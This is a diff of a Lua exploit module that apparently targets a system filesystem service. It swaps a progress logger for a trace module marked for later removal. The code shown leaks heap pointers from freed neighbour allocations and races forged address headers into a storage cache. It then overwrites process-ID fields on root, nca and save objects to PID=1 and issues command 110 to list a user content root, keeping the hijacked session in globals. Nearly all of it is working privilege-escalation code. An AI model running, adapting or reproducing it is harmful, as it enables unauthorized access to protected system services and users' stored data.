@@ -25,13 +25,7 @@ local ZERO_56    = str_rep("\0", 56)
 local ZERO_0X3FE0 = str_rep("\0", 0x4000 - 32)
 local POISON_16  = str_rep(str_char(0xA5), 16)
 
-local function prog(tag, msg)
-    if not _G.S2_PROGRESS_FILE then return end
-    pcall(function()
-        local f = io.open(_G.S2_PROGRESS_FILE, "a")
-        if f then f:write(str_format("%s %s\n", tag, tostring(msg))); f:close() end
-    end)
-end
+local s2p = require("s2_prog") -- [S2_TRACE_REMOVE]
 
 function M.prepare_release_neighbors(rt, fs, setup, config, alias_res, log_fn)
     local function log(msg) if log_fn then log_fn(msg) end end
@@ -302,7 +296,7 @@ function M.release_neighbors_and_find_pointers(rt, fs, setup, config, alias_res,
             local pc = pointer_candidates[i]
             parts[#parts + 1] = str_format("0x%x/s%d/%s@0x%x", pc.target, pc.strength, tostring(pc.neighbor), pc.offset)
         end
-        prog("LEAK", str_format("pre=%d found=%d add=%d cands=%s", pre_links, window_found, window_links, tbl_concat(parts, ",")))
+        s2p.log("L", str_format("pre=%d found=%d add=%d cands=%s", pre_links, window_found, window_links, tbl_concat(parts, ",")))
     end
 
     table.sort(pointer_candidates, function(a, b)
@@ -380,6 +374,7 @@ function M.qualify_cache_bucket_period(rt, fs, setup, config, campaign_state, ca
     local ctrl_hex = (ctrl.error == 0) and P.hex(rt.rd(ctrl_buf, 16)) or ""
     if ctrl.error ~= 0 then return false end
 
+    s2p.t("p1") -- [S2_TRACE_REMOVE]
     local p1 = RACE.install_address_header(rt, fs, setup, config, campaign_state,
         {0xC2, 0x80, 0x02}, "cache-period-prefix", log_fn, should_stop)
     if not p1.ok then return false end
@@ -391,6 +386,7 @@ function M.qualify_cache_bucket_period(rt, fs, setup, config, campaign_state, ca
     local al = fs.ipc_storage_read(candidate_handle, config.ALIAS_OFFSET or 0x14a0000, 16, al_buf)
     local al_hex = (al.error == 0) and P.hex(rt.rd(al_buf, 16)) or ""
 
+    s2p.t("p2") -- [S2_TRACE_REMOVE]
     local p2 = RACE.install_address_header(rt, fs, setup, config, campaign_state,
         {}, "cache-period-zero", log_fn, should_stop)
     if not p2.ok then return false end
@@ -424,7 +420,7 @@ end
 function M.qualify_and_promote(rt, fs, setup, config, campaign_state, alias_res, pointer_candidates, log_fn, should_stop)
     local function log(msg) if log_fn then log_fn(msg) end end
     campaign_state.promotionDeadline = rt.now_ms() + (config.PROMOTION_BUDGET_MS or 90000)
-    prog("PROMOTE", str_format("start pc=%d", #pointer_candidates))
+    s2p.t(str_format("start pc=%d", #pointer_candidates))
     local candidate_handle = alias_res.candidateHandle
     local prime_hex        = alias_res.primeHex
 
@@ -472,13 +468,13 @@ function M.qualify_and_promote(rt, fs, setup, config, campaign_state, alias_res,
     if #candidate_plans == 0 then
         return {ok = false, failureReason = "no-valid-address-plans"}
     end
-    prog("PROMOTE", str_format("plans=%d", #candidate_plans))
+    s2p.t(str_format("plans=%d", #candidate_plans))
 
     alias_res.activeReadOffset = 0x28000
     if not M.qualify_cache_bucket_period(rt, fs, setup, config, campaign_state, candidate_handle, prime_hex, log_fn, should_stop) then
         return {ok = false, failureReason = "cache-bucket-period-unqualified"}
     end
-    prog("PROMOTE", "period ok")
+    s2p.t("period ok")
 
     local capture_buf = rt.alloc_page(config.ROOT_CAPTURE_CHUNK + 0x2000)
     local ord_buf     = rt.alloc_page(config.CONTROL_SIZE + 0x1000)
@@ -498,10 +494,10 @@ function M.qualify_and_promote(rt, fs, setup, config, campaign_state, alias_res,
             break
         end
         alias_res.activeReadOffset = plan.readOffset
-        prog("PROMOTE", str_format("address ai=%d target=0x%x readOff=0x%x bias=0x%x", ai, plan.target, plan.readOffset, plan.addressBias))
+        s2p.t(str_format("address ai=%d target=0x%x readOff=0x%x bias=0x%x", ai, plan.target, plan.readOffset, plan.addressBias))
         local hc = RACE.install_address_header(rt, fs, setup, config, campaign_state,
             plan.bytes, "cache-address-" .. ai, log_fn, should_stop)
-        prog("PROMOTE", str_format("address ai=%d ok=%s safe=%s", ai, tostring(hc.ok), tostring(campaign_state.workerStateSafe)))
+        s2p.t(str_format("address ai=%d ok=%s safe=%s", ai, tostring(hc.ok), tostring(campaign_state.workerStateSafe)))
         if not hc.ok or not campaign_state.workerStateSafe then
             return {ok = false, failureReason = "address-header-install-failed"}
         end
@@ -514,10 +510,10 @@ function M.qualify_and_promote(rt, fs, setup, config, campaign_state, alias_res,
         local differs    = (ra.error == 0 and not rt.buffers_equal_fast(buf_a, ord_buf, config.CONTROL_SIZE))
         local non_poison = (ra.error == 0 and rt.has_byte_different_fast(buf_a, config.CONTROL_SIZE, 0xA5))
 
-        prog("PROMOTE", str_format("address read ai=%d stable=%s differs=%s non_poison=%s", ai, tostring(stable), tostring(differs), tostring(non_poison)))
+        s2p.t(str_format("address read ai=%d stable=%s differs=%s non_poison=%s", ai, tostring(stable), tostring(differs), tostring(non_poison)))
         if stable and differs and non_poison then
             local md = M.discover_metadata_anchors(rt, fs, config, plan, candidate_handle, capture_buf, log_fn, scan_should_stop)
-            prog("PROMOTE", str_format("scan ai=%d ok=%s anchors=%d err=%s", ai, tostring(md.ok), #(md.anchors or {}), tostring(md.error)))
+            s2p.t(str_format("scan ai=%d ok=%s anchors=%d err=%s", ai, tostring(md.ok), #(md.anchors or {}), tostring(md.error)))
             if md.aborted then return {ok = false, failureReason = "scan-aborted"} end
             for mi = 1, #(md.anchors or {}) do
                 local anchor = md.anchors[mi]
@@ -528,6 +524,7 @@ function M.qualify_and_promote(rt, fs, setup, config, campaign_state, alias_res,
                 local ok_mp, mplan = pcall(FS.build_lower_window_plan, page, storage_size, config.ROOT_CAPTURE_CHUNK, pts)
                 if ok_mp and mplan and fs.check_address_header_encoding(mplan.bytes, setup.handles.savedHandle).ok then
                     alias_res.activeReadOffset = mplan.readOffset
+                    s2p.t("mh") -- [S2_TRACE_REMOVE]
                     local mhc = RACE.install_address_header(rt, fs, setup, config, campaign_state,
                         mplan.bytes, "cache-meta-" .. mi, log_fn, should_stop)
                     if not mhc.ok then break end
@@ -535,6 +532,7 @@ function M.qualify_and_promote(rt, fs, setup, config, campaign_state, alias_res,
                     local pwin = {start = page, ["end"] = page + anchor.window.length}
                     local pa = M.read_fs_address_bytes(rt, fs, config, mplan, candidate_handle, page, anchor.window.length, buf_a, pwin)
                     local pb = pa.ok and M.read_fs_address_bytes(rt, fs, config, mplan, candidate_handle, page, anchor.window.length, buf_b, pwin) or {ok = false}
+                    s2p.mr(pa, pb, anchor) -- [S2_TRACE_REMOVE]
                     if pa.ok and pb.ok then
                         local aoff = anchor.window.anchorOffset
                         if P.u64(pa.str, aoff) == anchor.nodeAddress and
@@ -542,7 +540,7 @@ function M.qualify_and_promote(rt, fs, setup, config, campaign_state, alias_res,
                            P.u64(pb.str, aoff) == anchor.nodeAddress then
                             local id_res = M.inspect_fsp_identity_targets(rt, fs, config, mplan, candidate_handle, capture_buf, log_fn, scan_should_stop)
                             if id_res.aborted then return {ok = false, failureReason = "scan-aborted"} end
-                            prog("PROMOTE", str_format("identity ok=%s aborted=%s", tostring(id_res.ok), tostring(id_res.aborted)))
+                            s2p.t(str_format("identity ok=%s aborted=%s", tostring(id_res.ok), tostring(id_res.aborted)))
                             if id_res.ok then
                                 local wc = candidate_plans[ai].candidate
                                 local wh = (wc.changedHeader and wc.changedHeader > 0)
@@ -580,6 +578,7 @@ function M.qualify_and_promote(rt, fs, setup, config, campaign_state, alias_res,
     local before_arr = nil
     alias_res.activeReadOffset = array_plan.readOffset
     for _ = 1, 6 do
+        s2p.t("a" .. _) -- [S2_TRACE_REMOVE]
         local ahc = RACE.install_address_header(rt, fs, setup, config, campaign_state,
             array_plan.bytes, "cache-retained-array", log_fn, should_stop)
         if not ahc.ok then
@@ -595,7 +594,7 @@ function M.qualify_and_promote(rt, fs, setup, config, campaign_state, alias_res,
     if not before_arr then
         return {ok = false, failureReason = "retained-array-snapshot-failed"}
     end
-    prog("PROMOTE", str_format("array snapshot ok array=0x%x owner=0x%x", array_addr, owner_addr))
+    s2p.t(str_format("array snapshot ok array=0x%x owner=0x%x", array_addr, owner_addr))
     alias_res.retainedEndpointActive = true
 
     local write_buf = rt.alloc_page(0x1000)
@@ -678,7 +677,7 @@ function M.qualify_and_promote(rt, fs, setup, config, campaign_state, alias_res,
         end
     end
 
-    prog("PROMOTE", "owner read")
+    s2p.t("owner read")
     set_retained_pointer(owner_addr)
     local owner_before = logical_read(data_offset, 0x78)
     assert(P.u32(owner_before, 0x58) == 10, "retained owner count before disable ~= 10")
@@ -691,7 +690,7 @@ function M.qualify_and_promote(rt, fs, setup, config, campaign_state, alias_res,
             off = data_offset, entry = ep.dataEntryOffset, log = log}
     end
 
-    prog("PROMOTE", "pid writes start")
+    s2p.t("pid writes start")
     for _, field in ipairs(targets.fields) do
         local cur = retained_read(field.object, field.objectSize)
         assert(cur == field.beforeStr, field.name .. " changed before PID write")
@@ -702,7 +701,7 @@ function M.qualify_and_promote(rt, fs, setup, config, campaign_state, alias_res,
         local after = retained_read(field.object, field.objectSize)
         assert(after == expected, field.name .. " PID=1 verification failed")
     end
-    prog("PROMOTE", "pid writes done")
+    s2p.t("pid writes done")
     set_retained_pointer(array_addr)
     log("PROMOTION: all 3 objects (root, nca, save) verified with PID=1")
     pcall(function()
@@ -711,7 +710,8 @@ function M.qualify_and_promote(rt, fs, setup, config, campaign_state, alias_res,
             targets.domainLayout.rootVptr)
     end)
 
-    prog("PROMOTE", "probe done")
+    s2p.t("probe done")
+    s2p.t("c110") -- [S2_TRACE_REMOVE]
     local cmd110_pkt = P.domain_packet(domain_session.rootObj, 110, P.u32s(1))
     local open_rep = fs.send_packet(domain_session.handle, cmd110_pkt, setup.pktBuf, {domain = true, data_size = 0})
     assert(open_rep.transport == 0 and open_rep.result == 0 and #open_rep.objects == 1,
@@ -725,7 +725,8 @@ function M.qualify_and_promote(rt, fs, setup, config, campaign_state, alias_res,
     assert(listing.error == 0, "User content root listing failed")
     log(str_format("FINAL ACCESS: User content root listed (%d entries)", #listing.entries))
 
-    prog("PROMOTE", "cmd110 ok")
+    s2p.t("cmd110 ok")
+    s2p.t("gset") -- [S2_TRACE_REMOVE]
     _G.fspSrv = domain_session
     _G.fsKaihen = {
         domainSession   = {handle = domain_session.handle, rootObj = domain_session.rootObj},
